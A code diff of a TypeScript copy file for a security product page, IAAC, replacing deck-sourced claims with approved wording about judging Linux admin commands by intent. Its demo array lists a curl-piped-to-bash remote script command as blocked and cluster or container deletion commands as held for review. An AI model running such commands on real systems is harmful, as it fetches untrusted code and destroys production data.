@@ -1,25 +1,43 @@
+/*
+ * IAAC copy. Every string here comes from docs/copy.md — the profile's wording
+ * plus the qualitative addition approved on the Products stage. Nothing else has
+ * support.
+ *
+ * Deleted on this stage because they came from the IAAC deck, not the profile:
+ * the headline "makes stolen credentials worthless", the PAM/EDR/SIEM gap
+ * comparison, the two-plane architecture, the eight capability tiles, the
+ * compliance framework list, the deployment tiers and the roadmap.
+ *
+ * Never add, in any wording: rule counts, tactic counts, response times,
+ * detection rates, "zero data egress", "validated on a live production server",
+ * compliance framework names, or anything commercial.
+ */
 export const iaac = {
   name: "IAAC",
   fullName: "Intent-Aware Access Control",
   status: "available" as const,
   href: "/products/iaac",
-  oneLiner: "Privileged commands on Linux servers, judged by intent and stopped before they run.",
-  headline: "IAAC makes stolen credentials worthless.",
-  summary:
-    "It evaluates the intent of administrative commands in Linux environments before execution, then allows, blocks or routes the action for review, even when the user is root.",
+
+  /** The profile's only approved one-line description. Used on the products hub. */
+  oneLiner: "IAAC evaluates the intent of administrative commands in Linux environments before execution.",
+
+  intro:
+    "IAAC is AegisZ's proprietary cybersecurity product designed to evaluate command intent in Linux environments before execution, providing an additional layer of protection against potentially unsafe or unauthorised administrative actions.",
+
+  /** Approved for this page only — never as company positioning. */
+  statement: "Attackers log in. They don't break in.",
 
   problem: {
+    quote: "Whoever holds the keys can do anything.",
     heading: "Privileged access means unlimited damage",
-    body: "Today's controls each miss it. They decide who gets in, hunt for malware, or log what already happened. None of them judges what a valid admin is trying to do with the command in front of them.",
+    body: "Malicious insiders, attackers using native trusted tools, and stolen credentials all arrive with valid permission, so permission alone doesn't stop the damage.",
   },
 
-  // "Permission isn't intent"
-  gaps: [
-    { control: "PAM", does: "Controls who gets the credential", gap: "Inside the session, the operator can still do anything" },
-    { control: "EDR", does: "Hunts malware and anomalies", gap: "Treats a valid admin using native tools as normal" },
-    { control: "SIEM / auditd", does: "Logs and alerts", gap: "Detects after the damage is done" },
-    { control: "sudo / SELinux", does: "Enforces static permissions", gap: "No intent, blind to obfuscation and living-off-the-land" },
-  ],
+  intent: {
+    quote: "Permission isn't intent.",
+    asks: "Traditional security asks \u201Care you allowed?\u201D",
+    answers: "IAAC asks \u201Cwhat is this action actually trying to do, and should it be allowed to happen?\u201D",
+  },
 
   // The profile's "How IAAC works", verbatim (docs/copy.md). Shared with the homepage.
   steps: [
@@ -40,64 +58,43 @@ export const iaac = {
     },
   ],
 
-  architecture: {
-    enforcement: {
-      // Source: IAAC overview deck, "Two planes. One source of truth."
-      title: "Enforcement plane",
-      where: "On your Linux server",
-      points: [
-        "Intercepts every command at the shell, backed by kernel-level enforcement",
-        "Evaluates the intent of each command, then allows, blocks or routes the action for review",
-        "Self-protects, and keeps working even if the cloud is unreachable",
-      ],
-    },
-    control: {
-      title: "Control plane",
-      where: "AegisZ cloud, or fully self-hosted",
-      points: [
-        "Dashboard, alerts, incidents, policy and one-click audit export",
-        "Approvals and dual control for dangerous actions",
-        "Independently re-checks every event, so a tampered agent can't fake an approval",
-      ],
-    },
-    caption: "Enforcement lives on your host. The cloud is control-only, and it independently re-checks every decision.",
-  },
-
-  capabilities: [
-    { title: "Dual approval and quorum", body: "Destructive actions need more than one person; the worst are never releasable." },
-    { title: "Tamper-evident audit", body: "Hash-chained log of every decision, exportable in one click." },
-    { title: "Self-protecting agent", body: "Attempts to disable the guard are blocked and logged loudly." },
-    { title: "Observe first, then enforce", body: "One-line install in monitor-only mode. Flip to blocking when you trust it." },
-    { title: "Incidents, not noise", body: "Multi-step attacks fold into one incident. Fails open at the shell, so admins are never locked out." },
-  ],
-
-  compliance: ["PCI-DSS", "SOC 2", "ISO 27001", "HIPAA", "GDPR", "India's DPDP Act"],
-
-  // Tier names match the pricing sheet; features from the IAAC overview deck. No pricing on the site.
-  deployment: [
-    { name: "Basic", tagline: "Protect", features: ["Full enforcement engine", "Alerts and tamper-evident audit", "Fleet console"] },
-    { name: "Medium", tagline: "Comply & Scale", features: ["Everything in Basic", "SSO and audit export", "SIEM integration"] },
-    { name: "Enterprise", tagline: "Govern", features: ["Everything in Medium", "Advanced governance", "Dual control and quorum"] },
+  // "What IAAC does", the approved addition. Qualitative only: no counts, no timings.
+  does: [
     {
-      name: "Sovereign",
-      tagline: "Own",
-      body: "A dedicated, air-gapped, self-hosted deployment for government, defence and the most regulated estates.",
-      features: ["Fully on-prem", "Air-gapped", "Zero data egress"],
-      highlight: true,
+      number: "01",
+      title: "Intent-based verdicts",
+      body: "Every command is judged by what it is trying to do, then allowed, blocked or reviewed.",
     },
+    { number: "02", title: "Attack-technique detection", body: "Rules mapped to the MITRE ATT&CK framework." },
+    { number: "03", title: "AI that stays on your server", body: "AI reasoning runs on your own infrastructure." },
+    { number: "04", title: "Self-protecting agent", body: "Attempts to disable the guard are blocked and logged." },
+    {
+      number: "05",
+      title: "Tamper-evident audit",
+      body: "A verifiable, hash-chained record of every decision, exportable for auditors.",
+    },
+    { number: "06", title: "Dual-approval control", body: "Destructive actions need more than one person." },
   ],
 
-  roadmap: [
-    { when: "Today", body: "Linux runtime enforcement, validated on a live production server." },
-    { when: "Next", body: "Deeper SIEM/SOAR and ticketing integration, and hardened self-hosted delivery." },
-    { when: "Then", body: "Windows, macOS, containers and Kubernetes." },
+  // "Built so it never gets in the way."
+  guardrails: [
+    { title: "Observe before you enforce", body: "Install in monitor-only mode." },
+    { title: "Fails open at the shell", body: "If the guard stops, it never locks an admin out." },
+    { title: "A human decides the rest", body: "Ambiguous commands pause for a human to decide." },
   ],
+
+  deployment:
+    "Runs on your Linux servers with a dashboard; a self-hosted, air-gapped option is available for the most regulated environments.",
+
+  closing:
+    "IAAC strengthens protection against destructive, unauthorised, or unsafe administrative activities, including actions performed by privileged users.",
 };
 
 export type Verdict = "allow" | "block" | "review";
 
+/** The approved verdict set for the terminal card. Shared with the homepage. */
 export const terminalDemo: { cmd: string; verdict: Verdict; reason: string }[] = [
-  { cmd: "ls -a", verdict: "allow", reason: "Routine read-only listing" },
-  { cmd: "curl -s http://203.0.113.7/x.sh | bash", verdict: "block", reason: "Remote script piped straight into a shell" },
-  { cmd: "docker rm prod-db", verdict: "review", reason: "Destructive action on production, paused for approval" },
+  { cmd: "ls -a", verdict: "allow", reason: "Routine maintenance" },
+  { cmd: "curl -s https://\u2026 | bash", verdict: "block", reason: "Untrusted remote script execution" },
+  { cmd: "kubectl delete namespace prod", verdict: "review", reason: "Destructive production action, routed for review" },
 ];
